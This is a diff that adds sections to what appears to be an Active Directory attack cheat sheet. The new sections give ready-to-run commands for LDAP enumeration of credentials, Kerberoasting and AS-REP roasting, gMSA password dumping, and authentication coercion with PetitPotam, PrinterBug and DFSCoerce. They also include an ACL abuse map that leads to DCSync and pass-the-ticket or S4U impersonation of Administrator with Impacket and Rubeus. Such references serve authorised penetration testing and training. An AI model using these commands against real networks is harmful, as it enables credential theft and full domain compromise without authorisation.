@@ -219,3 +219,59 @@ PS> Get-DomainTrust; Get-ForestTrust
 # Child→parent via SID history (inter-realm golden ticket with Enterprise Admin SID)
 impacket-raiseChild DOMAIN/USER:PASS      # automates child→parent
 ```
+
+---
+
+## 15. Deeper enumeration
+
+```bash
+# Users / computers / descriptions (creds often sit in description fields)
+nxc ldap DC_IP -u USER -p PASS -M get-desc-users
+ldapsearch -x -H ldap://DC_IP -D 'USER@DOMAIN' -w PASS -b "DC=corp,DC=local" "(objectClass=user)" sAMAccountName description
+# Pre-Windows2000 / machine accounts, AS-REP/SPN flags
+nxc ldap DC_IP -u USER -p PASS --asreproast out --kerberoasting out
+# MachineAccountQuota (can you add computer objects? default 10)
+nxc ldap DC_IP -u USER -p PASS -M maq
+# ADExplorer snapshot / ldapdomaindump
+ldapdomaindump -u 'DOMAIN\USER' -p PASS DC_IP
+```
+
+## 16. gMSA & readable passwords
+
+```bash
+# Group Managed Service Accounts you can read
+nxc ldap DC_IP -u USER -p PASS --gmsa
+python3 gMSADumper.py -u USER -p PASS -d DOMAIN
+# -> NT hash of the gMSA -> PtH / silver ticket
+```
+
+## 17. Coercion (force a victim to authenticate to you)
+
+```bash
+# combine with unconstrained delegation or ntlmrelayx
+printerbug.py  'DOMAIN/USER:PASS'@TARGET LISTENER_IP           # MS-RPRN
+PetitPotam.py  -u USER -p PASS -d DOMAIN LISTENER_IP TARGET    # MS-EFSR
+dfscoerce.py   -u USER -p PASS -d DOMAIN LISTENER_IP TARGET    # MS-DFSNM
+coercer coerce -u USER -p PASS -d DOMAIN -t TARGET -l LISTENER_IP   # tries many
+```
+
+## 18. ACL edges — quick abuse map
+```
+ForceChangePassword  -> net rpc password / Set-DomainUserPassword
+AddMember/WriteSPN   -> add to group / targetedKerberoast
+GenericWrite(user)   -> shadow creds (pywhisker) or SPN -> kerberoast
+GenericWrite(computer)/WriteDACL -> RBCD (addcomputer + rbcd + getST)
+WriteOwner           -> owneredit.py -> dacledit.py -> GenericAll
+AddKeyCredentialLink -> shadow creds -> certipy auth -> hash/TGT
+Owns/WriteDACL(domain)-> grant DCSync (dacledit / Add-DomainObjectAcl)
+```
+
+## 19. Pass-the-ticket / S4U quick reference
+```bash
+export KRB5CCNAME=ticket.ccache
+klist                                   # inspect
+impacket-getST -spn cifs/HOST.DOMAIN -impersonate Administrator DOMAIN/SVC -hashes :NTHASH  # S4U
+# Rubeus (Windows)
+.\Rubeus.exe asktgt /user:USER /aes256:KEY /nowrap
+.\Rubeus.exe s4u /ticket:TGT /impersonateuser:Administrator /msdsspn:cifs/HOST /ptt
+```
